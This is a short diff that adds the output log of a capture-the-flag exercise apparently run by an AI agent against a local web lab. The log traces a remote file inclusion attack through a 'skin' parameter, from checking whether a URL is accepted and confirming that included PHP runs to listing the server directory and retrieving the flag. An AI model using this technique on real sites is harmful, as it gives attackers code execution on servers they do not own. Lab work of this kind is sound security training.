@@ -1,0 +1,9 @@
+[*] Normal use: ?skin=default_skin.txt
+    default: <style>body{font-family:sans-serif}</style>
+[*] Is a URL accepted? Host a harmless marker first
+    marker: RFI-42
+[*] 'RFI-42' means our PHP was executed (not just printed). Where are we on disk?
+    where: http://localhost:5001/page | /home/claude/ctf-team-knowledge/scripts/labs/web-lab/php | theme.php | .,..,about.php,config.php,default_skin.txt,home.php,index.php,rfi_flag.txt,router.php,theme.php,upload.php,upload_flag.txt,uploads
+[*] __DIR__ is the ATTACKER URL (the included file's location), so use SCRIPT_FILENAME
+    response: FLAG{include_over_http_is_rce}
+[+] FLAG: FLAG{include_over_http_is_rce}
